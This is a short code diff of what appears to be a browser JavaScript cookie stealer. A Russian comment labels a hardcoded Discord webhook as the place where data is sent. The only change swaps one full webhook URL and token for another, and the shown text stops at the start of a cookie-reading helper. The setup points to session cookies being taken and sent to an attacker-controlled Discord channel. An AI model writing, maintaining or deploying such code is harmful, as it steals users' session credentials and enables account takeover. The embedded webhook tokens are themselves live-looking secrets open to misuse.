@@ -1,7 +1,7 @@
 setTimeout(() => {
 (async function() {
     // Вебхук для отправки данных. Вставлен напрямую для демонстрации.
-    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1462019651100868643/f_MurBJ4ziBIKtuSxjDwHQUMVxsB8jhHgfTrHg9EpbG_t_HtNWsm3LFL6hfN-MjLRxsH';
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1462142153928085712/BOVtKJ7c6sZYfXShkeiE1HW7ANdnRflkt_b20gXudlQSGWpoLLq2zFx02pRHGj0nzFAZ';
 
     // Функция для получения куки
     const getCookie = (name) => {
